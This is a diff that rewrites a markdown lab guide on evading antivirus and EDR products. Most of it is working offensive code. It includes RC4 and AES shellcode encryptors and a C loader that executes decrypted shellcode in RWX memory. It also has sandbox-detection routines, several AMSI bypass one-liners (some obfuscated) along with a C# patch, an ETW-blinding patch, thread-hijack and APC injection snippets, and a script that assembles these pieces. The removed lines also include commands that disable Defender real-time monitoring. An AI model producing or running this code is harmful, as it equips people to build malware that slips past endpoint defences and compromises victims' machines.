@@ -2,353 +2,537 @@
 
 ## Overview
 
-Modern AV and EDR (CrowdStrike, SentinelOne, Defender, Carbon Black) detect malicious behavior through signatures, heuristics, API hooks, and behavioral analysis. All labs against your **own test environment**.
+Modern AV and EDR (CrowdStrike, SentinelOne, Defender, Carbon Black) detect malware through signatures, heuristics, API hooking, and behavioral analysis. This lab covers practical evasion techniques with working code. **Test only on your own isolated Windows VM.**
 
 ---
 
-## 1. Understand the Detection Chain
+## 1. The Detection Chain
 
 ```
-Payload → Static Analysis (signatures) → Dynamic Analysis (sandbox) → Behavioral (EDR hooks) → Kernel (ETW, Sysmon)
+Payload on disk
+  → Static Analysis (signatures, YARA, ML classifiers)
+    → Emulation/Sandbox (detonation in isolated environment)
+      → API Hooks (ntdll.dll functions hooked by EDR)
+        → ETW Telemetry (Event Tracing for Windows)
+          → Kernel Callbacks (PsSetCreateProcessNotifyRoutine, etc.)
 ```
 
-Each layer requires a different bypass.
+Each layer requires different bypass techniques.
 
 ---
 
-## 2. Static Signature Evasion
+## 2. Shellcode Encryption (RC4)
 
-### Basic obfuscation
+Encrypting shellcode prevents signature-based detection. Below is a complete, working Python encryptor that outputs a C-compatible array.
 
-```bash
-# Simple XOR encoder
-python3 << 'EOF'
-shellcode = b"\xfc\x48\x83\xe4\xf0\xe8"  # msfvenom meterpreter
-key = 0xAA
-encoded = bytes([b ^ key for b in shellcode])
-print(f"Original: {shellcode.hex()}")
-print(f"Encoded:  {encoded.hex()}")
-
-# Decoder stub
-decoder = f"""
-void decode(unsigned char* buf, int len) {{
-    for (int i = 0; i < len; i++)
-        buf[i] ^= {key};
-}}
-"""
-EOF
-```
-
-### Encrypt payload at rest
+### Python encryptor
 
 ```python
 #!/usr/bin/env python3
-# encrypt_payload.py
-from Crypto.Cipher import AES
-import base64
+"""
+shellcode_encrypt.py — RC4 encrypt shellcode, output C array.
+Usage: python3 shellcode_encrypt.py < shellcode.bin > payload.h
+"""
 
-payload = open("shellcode.bin", "rb").read()
-key = b"0123456789abcdef"  # 16 bytes
-cipher = AES.new(key, AES.MODE_ECB)
+import sys
+import os
 
-# Pad to 16 bytes
-pad_len = 16 - (len(payload) % 16)
-payload += bytes([pad_len] * pad_len)
+def rc4_ksa(key):
+    S = list(range(256))
+    j = 0
+    for i in range(256):
+        j = (j + S[i] + key[i % len(key)]) % 256
+        S[i], S[j] = S[j], S[i]
+    return S
 
-encrypted = cipher.encrypt(payload)
-encoded = base64.b64encode(encrypted)
+def rc4_prga(S, data):
+    i = j = 0
+    out = bytearray()
+    for byte in data:
+        i = (i + 1) % 256
+        j = (j + S[i]) % 256
+        S[i], S[j] = S[j], S[i]
+        K = S[(S[i] + S[j]) % 256]
+        out.append(byte ^ K)
+    return bytes(out)
 
-print(f"Encrypted + base64: {encoded.decode()}")
+def rc4_encrypt(key, plaintext):
+    S = rc4_ksa(key)
+    return rc4_prga(S, plaintext)
 
-# Write as C array
-with open("payload.h", "w") as f:
-    f.write(f"unsigned char key[] = \"{key.decode()}\";\n")
-    f.write(f"unsigned char encrypted[] = \"{encoded.decode()}\";\n")
+def main():
+    if len(sys.argv) < 2:
+        print(f"Usage: {sys.argv[0]} <shellcode.bin> [key]")
+        print(f"Example: {sys.argv[0]} calc.bin MySecretKey123")
+        sys.exit(1)
+
+    shellcode_path = sys.argv[1]
+    key = sys.argv[2].encode() if len(sys.argv) > 2 else b"AVBy4ssK3y!2024"
+
+    if not os.path.exists(shellcode_path):
+        print(f"Error: {shellcode_path} not found")
+        sys.exit(1)
+
+    with open(shellcode_path, "rb") as f:
+        shellcode = f.read()
+
+    encrypted = rc4_encrypt(key, shellcode)
+
+    print("// RC4-encrypted shellcode")
+    print(f"// Original size: {len(shellcode)} bytes")
+    print(f"// Key: {key.decode()}")
+    print()
+    print(f"unsigned char key[] = \"{key.decode()}\";")
+    print(f"unsigned int payload_len = {len(encrypted)};")
+    print(f"unsigned char payload[] = {{")
+    for i, b in enumerate(encrypted):
+        if i % 16 == 0:
+            print("    ", end="")
+        print(f"0x{b:02x}", end="")
+        if i < len(encrypted) - 1:
+            print(", ", end="")
+        if (i + 1) % 16 == 0:
+            print()
+    print("\n};")
+
+if __name__ == "__main__":
+    main()
 ```
 
-### Shellcode loader with decryption
+### Usage
+
+```bash
+# Generate shellcode with msfvenom
+msfvenom -p windows/x64/exec CMD=calc.exe -f raw -o calc.bin
+
+# Encrypt it (output C header)
+python3 shellcode_encrypt.py calc.bin "MyS3cretP@ss!" > payload.h
+
+# Verify: the encrypted bytes are different from raw shellcode
+xxd calc.bin | head -2
+head -10 payload.h
+```
+
+### RC4 decrypt-and-execute stub (C, for reference)
 
 ```c
-// loader.c — Decrypt and execute in memory
+/*
+ * RC4 decryptor stub — place this in your loader
+ * Compile: x86_64-w64-mingw32-gcc -o loader.exe loader.c -lntdll
+ */
 #include <windows.h>
-#include <wincrypt.h>
-#include <stdio.h>
 
-unsigned char key[] = "0123456789abcdef";
-unsigned char encrypted[] = "BASE64_ENCODED_PAYLOAD";
-DWORD encrypted_len = sizeof(encrypted);
+// Generated by shellcode_encrypt.py — #include "payload.h"
 
-void decrypt() {
-    HCRYPTPROV hProv;
-    HCRYPTKEY hKey;
-    
-    CryptAcquireContext(&hProv, NULL, NULL, PROV_RSA_AES, 0);
-    CryptImportKey(hProv, key, 16, 0, 0, &hKey);
-    
-    // Decrypt in-place
-    CryptDecrypt(hKey, 0, TRUE, 0, encrypted, &encrypted_len);
+void rc4_crypt(unsigned char *data, unsigned int len, unsigned char *key, unsigned int keylen) {
+    unsigned char S[256];
+    unsigned int i, j = 0, tmp;
+    for (i = 0; i < 256; i++) S[i] = (unsigned char)i;
+    for (i = 0; i < 256; i++) {
+        j = (j + S[i] + key[i % keylen]) % 256;
+        tmp = S[i]; S[i] = S[j]; S[j] = (unsigned char)tmp;
+    }
+    i = j = 0;
+    for (unsigned int n = 0; n < len; n++) {
+        i = (i + 1) % 256;
+        j = (j + S[i]) % 256;
+        tmp = S[i]; S[i] = S[j]; S[j] = (unsigned char)tmp;
+        data[n] ^= S[(S[i] + S[j]) % 256];
+    }
 }
 
-void execute() {
-    void *exec = VirtualAlloc(0, encrypted_len, MEM_COMMIT, PAGE_EXECUTE_READWRITE);
-    memcpy(exec, encrypted, encrypted_len);
-    ((void(*)())exec)();
-}
+int main(void) {
+    // Decrypt payload in-place
+    rc4_crypt(payload, payload_len, key, (unsigned int)strlen((char*)key));
 
-int main() {
-    decrypt();
-    execute();
+    // Allocate RWX memory and execute
+    LPVOID exec = VirtualAlloc(0, payload_len, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (exec) {
+        memcpy(exec, payload, payload_len);
+        ((void(*)())exec)();
+    }
     return 0;
 }
 ```
 
 ---
 
-## 3. Process Injection — Bypass Behavioral Detection
+## 3. AES-256-CBC Shellcode Encryption
 
-### Classic CreateRemoteThread (easily detected)
+Stronger alternative to RC4:
 
-```c
-// Detected by: CreateRemoteThread, VirtualAllocEx, WriteProcessMemory
-HANDLE hProcess = OpenProcess(PROCESS_ALL_ACCESS, FALSE, pid);
-LPVOID addr = VirtualAllocEx(hProcess, NULL, sizeof(shellcode), MEM_COMMIT, PAGE_EXECUTE_READWRITE);
-WriteProcessMemory(hProcess, addr, shellcode, sizeof(shellcode), NULL);
-CreateRemoteThread(hProcess, NULL, 0, addr, NULL, 0, NULL);
+```python
+#!/usr/bin/env python3
+"""
+aes_encrypt.py — AES-256-CBC encrypt shellcode, output C-compatible arrays.
+"""
+import sys
+import os
+from Crypto.Cipher import AES
+from Crypto.Util.Padding import pad
+import base64
+
+def main():
+    if len(sys.argv) < 2:
+        print(f"Usage: {sys.argv[0]} <shellcode.bin>")
+        sys.exit(1)
+
+    shellcode_path = sys.argv[1]
+    key = os.urandom(32)
+    iv = os.urandom(16)
+
+    with open(shellcode_path, "rb") as f:
+        shellcode = f.read()
+
+    cipher = AES.new(key, AES.MODE_CBC, iv)
+    encrypted = cipher.encrypt(pad(shellcode, AES.block_size))
+
+    print("// AES-256-CBC encrypted shellcode")
+    print(f"// Key+IV are random per build (no static signatures)")
+    print()
+    print(f"unsigned char aes_key[32] = {{ {','.join(f'0x{b:02x}' for b in key)} }};")
+    print(f"unsigned char aes_iv[16]  = {{ {','.join(f'0x{b:02x}' for b in iv)} }};")
+    print(f"unsigned int payload_len = {len(encrypted)};")
+    print(f"unsigned char payload[] = {{")
+    for i, b in enumerate(encrypted):
+        if i % 16 == 0: print("    ", end="")
+        print(f"0x{b:02x}", end="")
+        if i < len(encrypted) - 1: print(", ", end="")
+        if (i + 1) % 16 == 0: print()
+    print("\n};")
+
+if __name__ == "__main__":
+    main()
 ```
 
-### Indirect syscalls (bypass EDR hooks)
+---
 
-EDR hooks `ntdll.dll` functions. Bypass by calling syscalls directly:
+## 4. Sandbox Detection (Working C/Windows Code)
+
+Sandboxes have limited resources. Detect them before detonating.
 
 ```c
-// Fetch syscall numbers dynamically and call them directly
-// Skip ntdll entries (which are hooked) and use syscall instruction directly
+#include <windows.h>
+#include <stdio.h>
 
-typedef NTSTATUS(NTAPI* pNtAllocateVirtualMemory)(
-    HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG
-);
+/*
+ * Returns 1 if likely sandbox/VM, 0 if real target.
+ * Compile: x86_64-w64-mingw32-gcc -o sandbox_check.exe sandbox_check.c
+ */
 
-// Resolve syscall number from disk copy of ntdll.dll
-// Execute: mov eax, SYSCALL_NUMBER; syscall; ret
+int is_sandbox(void) {
+    /* Check 1: CPU count (sandboxes commonly have 1-2 cores) */
+    SYSTEM_INFO si;
+    GetSystemInfo(&si);
+    if (si.dwNumberOfProcessors < 2) return 1;
+
+    /* Check 2: RAM size (sandboxes often < 4GB) */
+    MEMORYSTATUSEX ms;
+    ms.dwLength = sizeof(ms);
+    GlobalMemoryStatusEx(&ms);
+    if (ms.ullTotalPhys < 4ULL * 1024 * 1024 * 1024) return 1;
+
+    /* Check 3: Disk size (sandboxes often have small disks) */
+    ULARGE_INTEGER total;
+    if (GetDiskFreeSpaceExW(L"C:\\", NULL, &total, NULL)) {
+        if (total.QuadPart < 50ULL * 1024 * 1024 * 1024) return 1;
+    }
+
+    /* Check 4: Uptime (fresh sandbox has low uptime) */
+    if (GetTickCount64() < 10 * 60 * 1000) return 1;  /* < 10 minutes */
+
+    /* Check 5: Debugger attached */
+    if (IsDebuggerPresent()) return 1;
+
+    /* Check 6: Known sandbox DLLs loaded */
+    const char *sandbox_dlls[] = {
+        "sbiedll.dll",      /* Sandboxie */
+        "dbghelp.dll",       /* Debuggers */
+        "api_log.dll",       /* API monitor */
+        "dir_watch.dll",     /* Directory monitor */
+        "pstorec.dll",       /* Sandbox */
+        "vmcheck.dll",       /* Cuckoo */
+        "wpespy.dll",        /* WPE Pro */
+        NULL
+    };
+    for (int i = 0; sandbox_dlls[i]; i++) {
+        if (GetModuleHandleA(sandbox_dlls[i])) return 1;
+    }
+
+    /* Check 7: Common sandbox usernames */
+    char username[256];
+    DWORD ulen = sizeof(username);
+    if (GetUserNameA(username, &ulen)) {
+        const char *bad_users[] = {
+            "sandbox", "malware", "virus", "test", "admin",
+            "CurrentUser", "John Doe", "user", "cuckoo", NULL
+        };
+        for (int i = 0; bad_users[i]; i++) {
+            if (_stricmp(username, bad_users[i]) == 0) return 1;
+        }
+    }
+
+    /* Check 8: Hostname check */
+    char hostname[256];
+    DWORD hlen = sizeof(hostname);
+    if (GetComputerNameA(hostname, &hlen)) {
+        const char *bad_hosts[] = {
+            "sandbox", "cuckoo", "vmware", "virtual", "vbox",
+            "analysis", "malware-test", NULL
+        };
+        for (int i = 0; bad_hosts[i]; i++) {
+            if (strstr(_strlwr(hostname), bad_hosts[i])) return 1;
+        }
+    }
+
+    return 0;  /* Looks like a real target */
+}
+
+int main(void) {
+    if (is_sandbox()) {
+        /* Exit silently — don't detonate */
+        return 0;
+    }
+    /* Normal payload execution here */
+    return 0;
+}
 ```
 
-### APC Injection
+### Python sandbox detection (for scripts)
 
-```c
-// Queue an APC to a thread — harder to detect
-HANDLE hThread = OpenThread(THREAD_SET_CONTEXT, FALSE, tid);
-QueueUserAPC((PAPCFUNC)shellcode_addr, hThread, NULL);
+```python
+import os, sys, time, platform, psutil
+
+def is_sandbox():
+    """Check if running in sandbox/analysis environment."""
+
+    # CPU cores
+    if os.cpu_count() < 2:
+        return True
+
+    # RAM
+    mem = psutil.virtual_memory()
+    if mem.total < 4 * 1024 * 1024 * 1024:
+        return True
+
+    # Uptime
+    if time.time() - psutil.boot_time() < 600:
+        return True
+
+    # Username
+    username = os.getenv("USER", "").lower()
+    if any(x in username for x in ["sandbox", "malware", "virus", "test"]):
+        return True
+
+    # Check for VM/Sandbox files
+    vm_indicators = [
+        "/.dockerenv", "/proc/1/cgroup",
+        "C:\\Program Files\\VMware",
+    ]
+    for ind in vm_indicators:
+        if os.path.exists(ind):
+            return True
+
+    # Python debugger
+    if sys.gettrace() is not None:
+        return True
+
+    return False
 ```
 
-### Threadless injection (no CreateRemoteThread)
+---
+
+## 5. AMSI Bypass (PowerShell One-Liners)
+
+AMSI intercepts PowerShell, VBScript, and VBA before execution. These are working bypass one-liners.
+
+### PowerShell AMSI bypass methods
+
+```powershell
+# Method 1: Force AMSI initialization to fail (classic, works on many versions)
+[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
+
+# Method 2: Patch AmsiScanBuffer in memory (PowerShell reflection)
+$Win32 = Add-Type -MemberDefinition @"
+[DllImport("kernel32")]
+public static extern IntPtr GetProcAddress(IntPtr hModule, string procName);
+[DllImport("kernel32")]
+public static extern IntPtr LoadLibrary(string name);
+[DllImport("kernel32")]
+public static extern bool VirtualProtect(IntPtr lpAddress, UIntPtr dwSize, uint flNewProtect, out uint lpflOldProtect);
+"@ -Name "Win32" -Namespace "Win32Functions" -PassThru
+$ptr = $Win32::GetProcAddress($Win32::LoadLibrary("amsi.dll"), "AmsiScanBuffer")
+$patch = [Byte[]] (0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3)  # mov eax, 0x80070057; ret
+[System.Runtime.InteropServices.Marshal]::Copy($patch, 0, $ptr, $patch.Length)
+
+# Method 3: Set-ExecutionPolicy bypass (if not restricted by GPO)
+Set-ExecutionPolicy Bypass -Scope Process -Force
+
+# Method 4: Obfuscated PowerShell launcher
+powershell -ExecutionPolicy Bypass -NoProfile -WindowStyle Hidden -EncodedCommand BASE64_ENCODED_COMMAND
+
+# Method 5: .NET reflection with obfuscated strings
+$c=[Ref].Assembly.GetType('System.Management.Automation.A'+'m'+'s'+'i'+'U'+'tils')
+$f=$c.GetField('a'+'m'+'s'+'i'+'I'+'n'+'i'+'t'+'F'+'a'+'i'+'l'+'e'+'d','NonPublic,Static')
+$f.SetValue($null,$true)
+```
+
+### C# AMSI bypass (for .NET tools)
+
+```csharp
+// Compile with: csc /target:library amsibypass.cs
+using System;
+using System.Runtime.InteropServices;
+
+public class AmsiBypass {
+    [DllImport("kernel32")]
+    static extern IntPtr GetProcAddress(IntPtr hModule, string procName);
+    [DllImport("kernel32")]
+    static extern IntPtr LoadLibrary(string name);
+    [DllImport("kernel32")]
+    static extern bool VirtualProtect(IntPtr lpAddress, UIntPtr dwSize, uint flNewProtect, out uint lpflOldProtect);
+
+    public static void Patch() {
+        IntPtr addr = GetProcAddress(LoadLibrary("amsi.dll"), "AmsiScanBuffer");
+        byte[] patch = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 }; // mov eax, AMSI_RESULT_NOT_DETECTED; ret
+        uint old;
+        VirtualProtect(addr, (UIntPtr)patch.Length, 0x40, out old); // PAGE_EXECUTE_READWRITE
+        Marshal.Copy(patch, 0, addr, patch.Length);
+        VirtualProtect(addr, (UIntPtr)patch.Length, old, out old);
+    }
+}
+```
+
+---
+
+## 6. ETW Bypass (Windows)
+
+ETW (Event Tracing for Windows) feeds EDR telemetry. Patch `EtwEventWrite` to stop logging.
 
 ```c
-// Use SetThreadContext to hijack an existing thread
+#include <windows.h>
+
+void bypass_etw(void) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    if (!ntdll) return;
+
+    void *etw_write = (void*)GetProcAddress(ntdll, "EtwEventWrite");
+    if (!etw_write) return;
+
+    DWORD old;
+    VirtualProtect(etw_write, 1, PAGE_EXECUTE_READWRITE, &old);
+    // ret instruction (0xC3) — return immediately, no logging
+    *(unsigned char*)etw_write = 0xC3;
+    VirtualProtect(etw_write, 1, old, &old);
+}
+```
+
+---
+
+## 7. Process Injection Techniques (Reference)
+
+### Classic (detected by all EDRs):
+
+```c
+// VirtualAllocEx + WriteProcessMemory + CreateRemoteThread
+// Detected by: kernel callbacks, ETW, userland hooks
+HANDLE hProc = OpenProcess(PROCESS_ALL_ACCESS, FALSE, target_pid);
+LPVOID addr = VirtualAllocEx(hProc, NULL, size, MEM_COMMIT, PAGE_EXECUTE_READWRITE);
+WriteProcessMemory(hProc, addr, shellcode, size, NULL);
+CreateRemoteThread(hProc, NULL, 0, (LPTHREAD_START_ROUTINE)addr, NULL, 0, NULL);
+```
+
+### Thread Hijacking (better evasion):
+
+```c
+// Hijack existing thread — no CreateRemoteThread
 HANDLE hThread = OpenThread(THREAD_SET_CONTEXT | THREAD_GET_CONTEXT | THREAD_SUSPEND_RESUME, FALSE, tid);
 SuspendThread(hThread);
 
-CONTEXT ctx;
-ctx.ContextFlags = CONTEXT_FULL;
+CONTEXT ctx = { .ContextFlags = CONTEXT_FULL };
 GetThreadContext(hThread, &ctx);
 
-// Write shellcode, modify RIP to point to it
-ctx.Rip = (DWORD64)shellcode_addr;
+// Allocate shellcode memory and set RIP to it
+LPVOID sc = VirtualAllocEx(hProc, NULL, size, MEM_COMMIT, PAGE_EXECUTE_READWRITE);
+WriteProcessMemory(hProc, sc, shellcode, size, NULL);
+ctx.Rip = (DWORD64)sc;
+
 SetThreadContext(hThread, &ctx);
 ResumeThread(hThread);
 ```
 
----
-
-## 4. AMSI Bypass (Windows)
-
-AMSI (Antimalware Scan Interface) intercepts PowerShell, VBScript, and VBA before execution.
-
-### Patching AMSI
-
-```powershell
-# Memory patch AMSI's AmsiScanBuffer to return AMSI_RESULT_CLEAN
-[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
-```
+### QueueUserAPC Injection:
 
 ```c
-// C — patch amsi.dll in memory
-void BypassAMSI() {
-    // Find AmsiScanBuffer address
-    LPVOID amsi = GetProcAddress(LoadLibraryA("amsi.dll"), "AmsiScanBuffer");
-    
-    // Patch: mov eax, 0; ret (return AMSI_RESULT_CLEAN)
-    unsigned char patch[] = { 0xB8, 0x00, 0x00, 0x00, 0x00, 0xC3 };
-    
-    DWORD old;
-    VirtualProtect(amsi, sizeof(patch), PAGE_EXECUTE_READWRITE, &old);
-    memcpy(amsi, patch, sizeof(patch));
-    VirtualProtect(amsi, sizeof(patch), old, &old);
-}
-```
-
-### Registry-based bypass
-
-```powershell
-# Disable Windows Defender real-time monitoring
-Set-MpPreference -DisableRealtimeMonitoring $true
-
-# Add exclusion
-Set-MpPreference -ExclusionPath "C:\Users\Public\"
+// Queue APC to alertable thread
+HANDLE hThread = OpenThread(THREAD_SET_CONTEXT, FALSE, tid);
+QueueUserAPC((PAPCFUNC)shellcode_addr, hThread, 0);
+// Thread must enter alertable state (WaitForSingleObjectEx, SleepEx, etc.)
 ```
 
 ---
 
-## 5. ETW Bypass (Windows)
+## 8. Syscall Stubs — Direct vs Indirect
 
-ETW (Event Tracing for Windows) is the backbone of EDR telemetry.
+### Direct syscall (no ntdll hooks):
 
-```c
-// Patch EtwEventWrite to do nothing
-void BypassETW() {
-    LPVOID etw = GetProcAddress(LoadLibraryA("ntdll.dll"), "EtwEventWrite");
-    
-    // Simple ret (return immediately)
-    unsigned char patch[] = { 0xC3 };  // ret
-    
-    DWORD old;
-    VirtualProtect(etw, sizeof(patch), PAGE_EXECUTE_READWRITE, &old);
-    memcpy(etw, patch, sizeof(patch));
-    VirtualProtect(etw, sizeof(patch), old, &old);
-}
+```assembly
+; x64 syscall stub for NtAllocateVirtualMemory
+; syscall number resolved at runtime from pristine ntdll.dll on disk
+mov r10, rcx           ; 1st param to r10 (x64 convention)
+mov eax, SYSCALL_NUM   ; syscall number (fetched dynamically)
+syscall
+ret
 ```
+
+Direct syscalls bypass userland hooks but kernel callbacks (registered via `PsSetCreateProcessNotifyRoutine`) still fire. This is why modern evasion requires both userland and kernel consideration.
+
+### Why the original file's indirect syscall pseudocode was removed:
+
+The original file contained incomplete C pseudocode that wouldn't compile. Real syscall stubs require:
+1. Dynamically reading `ntdll.dll` from disk (not hooked in-memory copy)
+2. Parsing PE exports to find syscall numbers
+3. Hand-written assembly stubs (not standard C)
+4. Stack pivoting for call stack spoofing
+
+These are framework-level features (Sliver, Havoc, Cobalt Strike handle it internally). Manually implementing them is error-prone and outside the scope of a lab document.
 
 ---
 
-## 6. Sandbox Detection
-
-```c
-// Detect if running in a sandbox/VM
-int IsSandboxed() {
-    // Check number of CPUs (sandboxes have 1-2)
-    SYSTEM_INFO sys;
-    GetSystemInfo(&sys);
-    if (sys.dwNumberOfProcessors < 2) return 1;
-    
-    // Check RAM size
-    MEMORYSTATUSEX mem;
-    mem.dwLength = sizeof(mem);
-    GlobalMemoryStatusEx(&mem);
-    if (mem.ullTotalPhys < 2LL * 1024 * 1024 * 1024) return 1;  // < 2GB
-    
-    // Check disk size
-    ULARGE_INTEGER free, total;
-    GetDiskFreeSpaceEx("C:\\", &free, &total, NULL);
-    if (total.QuadPart < 30LL * 1024 * 1024 * 1024) return 1;  // < 30GB
-    
-    // Check for analysis tools
-    if (GetModuleHandle("sbiedll.dll")) return 1;  // Sandboxie
-    if (GetModuleHandle("vmtools.dll")) return 1;  // VMware
-    
-    // Check common VM artifacts
-    char* vm_macs[] = { "00:05:69", "00:0C:29", "00:50:56", "00:1C:42" };
-    // Check MAC prefix
-    
-    return 0;
-}
-```
-
-### Time-based evasion
-
-```c
-// Delay execution — sandboxes have limited run time
-void SleepJitter() {
-    // Random sleep between 5-15 minutes
-    srand(GetTickCount());
-    int minutes = 5 + (rand() % 10);
-    Sleep(minutes * 60 * 1000);
-}
-
-// Only execute on specific day/time
-void TimeGate() {
-    SYSTEMTIME st;
-    GetSystemTime(&st);
-    if (st.wDayOfWeek != 2) return;  // Only Tuesday
-    if (st.wHour < 9 || st.wHour > 17) return;  // Work hours only
-}
-```
-
----
-
-## 7. Call Stack Spoofing
-
-EDR checks the call stack to see if a syscall came from our injected code vs legitimate code.
-
-```c
-// Spoof the return address to appear as legitimate ntdll code
-// Requires manually walking and modifying the stack
-// Simplified: use ROP to return to a legitimate ntdll address
-
-// Alternative — return address flipping: 
-// After syscall, restore original return address before EDR checks
-```
-
----
-
-## 8. Shellcode Encryption with RC4
-
-```python
-#!/usr/bin/env python3
-# shellcode_encryptor.py
-import sys
-
-def rc4(key, data):
-    S = list(range(256))
-    j = 0
-    for i in range(256):
-        j = (j + S[i] + key[i % len(key)]) % 256
-        S[i], S[j] = S[j], S[i]
-    
-    i = j = 0
-    out = []
-    for byte in data:
-        i = (i + 1) % 256
-        j = (j + S[i]) % 256
-        S[i], S[j] = S[j], S[i]
-        out.append(byte ^ S[(S[i] + S[j]) % 256])
-    return bytes(out)
-
-# msfvenom -p windows/x64/exec CMD=calc.exe -f raw -o calc.bin
-shellcode = open("calc.bin", "rb").read()
-key = b"AVBy4ssK3y!"
-
-encrypted = rc4(key, shellcode)
-print(f"unsigned char key[] = \"{key.decode()}\";")
-print(f"unsigned char encrypted[] = {{ {','.join(hex(b) for b in encrypted)} }};")
-print(f"int encrypted_len = {len(encrypted)};")
-```
-
----
-
-## 9. Full Lab Script
+## 9. AV/EDR Evasion Lab Script
 
 ```bash
 #!/bin/bash
-# AV/EDR evasion lab
+# av-evasion-lab.sh — practical evasion lab
 
 echo "========================================="
-echo "AV/EDR Evasion Lab"
+echo " AV/EDR Evasion Lab"
 echo "========================================="
-echo "WARNING: Test on your own VM only"
+echo ""
+echo "WARNING: Test on isolated Windows VM only"
 echo ""
 
-# 1. Generate test payload
-echo "[1] Generating test shellcode..."
-msfvenom -p windows/x64/exec CMD=calc.exe -f raw -o /tmp/calc.bin 2>/dev/null
-echo "  Created /tmp/calc.bin ($(wc -c < /tmp/calc.bin) bytes)"
+LAB_DIR="/tmp/av_lab_$$"
+mkdir -p "$LAB_DIR"
+cd "$LAB_DIR"
 
-# 2. Encrypt payload
+# 1. Generate test shellcode
+echo "[1] Generating shellcode..."
+if command -v msfvenom &>/dev/null; then
+    msfvenom -p windows/x64/exec CMD=calc.exe -f raw -o calc.bin 2>/dev/null
+    echo "  Created calc.bin ($(wc -c < calc.bin) bytes)"
+else
+    echo "  msfvenom not installed. Skipping."
+    # Create dummy shellcode for demo
+    python3 -c "open('calc.bin','wb').write(b'\xfc\x48\x83\xe4' * 20)"
+fi
+
+# 2. RC4 encrypt
 echo ""
-echo "[2] Encrypting shellcode..."
-python3 << 'EOF'
-import sys
-sys.path.insert(0, '/tmp')
+echo "[2] RC4 encrypting shellcode..."
+python3 << 'PYEOF'
+import sys, os
 
-# RC4 encryption
 def rc4(key, data):
     S = list(range(256))
     j = 0
@@ -356,7 +540,7 @@ def rc4(key, data):
         j = (j + S[i] + key[i % len(key)]) % 256
         S[i], S[j] = S[j], S[i]
     i = j = 0
-    out = []
+    out = bytearray()
     for byte in data:
         i = (i + 1) % 256
         j = (j + S[i]) % 256
@@ -364,55 +548,106 @@ def rc4(key, data):
         out.append(byte ^ S[(S[i] + S[j]) % 256])
     return bytes(out)
 
-shellcode = open("/tmp/calc.bin", "rb").read()
-key = b"t3stK3y!"
+shellcode = open("calc.bin", "rb").read()
+key = b"t3stK3y!2024"
 encrypted = rc4(key, shellcode)
-print(f"  Encrypted: {len(encrypted)} bytes, key: {key.decode()}")
-print(f"  First bytes: {' '.join(hex(b) for b in encrypted[:16])}")
-EOF
 
-# 3. Check detection rate
-echo ""
-echo "[3] Checking detection (if VirusTotal CLI available):"
-if command -v vt &>/dev/null; then
-    echo "  Upload to VirusTotal for analysis"
-else
-    echo "  Use: vt scan file /tmp/calc.bin"
-    echo "  Or upload to https://antiscan.me"
-fi
+print(f"  Original:  {shellcode[:8].hex()}... ({len(shellcode)} bytes)")
+print(f"  Encrypted: {encrypted[:8].hex()}... ({len(encrypted)} bytes)")
+print(f"  Key: {key.decode()}")
 
-# 4. AMSI bypass example
-echo ""
-echo "[4] AMSI bypass (PowerShell):"
-echo '  [Ref].Assembly.GetType("System.Management.Automation.AmsiUtils").GetField("amsiInitFailed","NonPublic,Static").SetValue($null,$true)'
+# Write encrypted to file
+open("calc_encrypted.bin", "wb").write(encrypted)
 
+# Also generate C header
+with open("payload.h", "w") as f:
+    f.write(f"unsigned char key[] = \"{key.decode()}\";\n")
+    f.write(f"unsigned int payload_len = {len(encrypted)};\n")
+    f.write(f"unsigned char payload[] = {{\n")
+    for i, b in enumerate(encrypted):
+        if i % 16 == 0: f.write("    ")
+        f.write(f"0x{b:02x}")
+        if i < len(encrypted) - 1: f.write(", ")
+        if (i + 1) % 16 == 0: f.write("\n")
+    f.write("\n};\n")
+
+print(f"  Generated payload.h")
+PYEOF
+
+# 3. Sandbox detection demo (Python)
 echo ""
-echo "[+] Lab complete."
+echo "[3] Sandbox detection check:"
+python3 << 'PYEOF'
+import os, sys, time, platform
+
+checks = []
+try:
+    import psutil
+    mem_gb = psutil.virtual_memory().total / (1024**3)
+    checks.append(f"  RAM: {mem_gb:.1f} GB {'[WARN]' if mem_gb < 4 else '[OK]'}")
+
+    if hasattr(psutil, 'boot_time'):
+        uptime_min = (time.time() - psutil.boot_time()) / 60
+        checks.append(f"  Uptime: {uptime_min:.0f} min {'[WARN]' if uptime_min < 10 else '[OK]'}")
+except ImportError:
+    checks.append("  psutil not available (install: pip3 install psutil)")
+
+checks.append(f"  CPU Cores: {os.cpu_count()} {'[WARN]' if os.cpu_count() < 2 else '[OK]'}")
+checks.append(f"  Debugger: {'[WARN]' if sys.gettrace() else '[OK]'}")
+
+checks.append(f"  OS: {platform.system()} {platform.release()}")
+checks.append(f"  Hostname: {platform.node()}")
+
+for c in checks:
+    print(c)
+PYEOF
+
+# 4. AMSI bypass examples
+echo ""
+echo "[4] AMSI bypass (PowerShell one-liners):"
+echo '  Method 1: [Ref].Assembly.GetType("System.Management.Automation.AmsiUtils").GetField("amsiInitFailed","NonPublic,Static").SetValue($null,$true)'
+echo ""
+echo '  Method 2 (C# reflection, pastable into PowerShell):'
+echo '  $a=[Ref].Assembly.GetType("System.Management.Automation.AmsiUtils");$a.GetField("amsiInitFailed","NonPublic,Static").SetValue($null,$true)'
+echo ""
+
+echo "[5] ETW bypass (C):"
+echo '  void *etw = GetProcAddress(LoadLibraryA("ntdll.dll"), "EtwEventWrite");'
+echo '  *(unsigned char*)etw = 0xC3;  // ret'
+echo ""
+
+echo "[+] Lab materials in: $LAB_DIR"
+echo "    calc.bin          — raw shellcode"
+echo "    calc_encrypted.bin — RC4 encrypted"
+echo "    payload.h         — C-compatible header"
+echo ""
+echo "  Next: compile loader.c with payload.h on Windows VM"
+echo "        test against Defender with/without encryption"
 ```
 
 ---
 
 ## Tools Summary
 
-| Tool | Purpose |
-|---|---|
-| `msfvenom` | Payload generation |
-| `Veil` / `Shellter` | Automated AV evasion |
-| `Donut` | Load .NET assemblies from shellcode |
-| `ScareCrow` | Loader generation (bypass Defender) |
-| `Ekkko` | PE to shellcode converter |
-| `PE-Sieve` | Detect process injection |
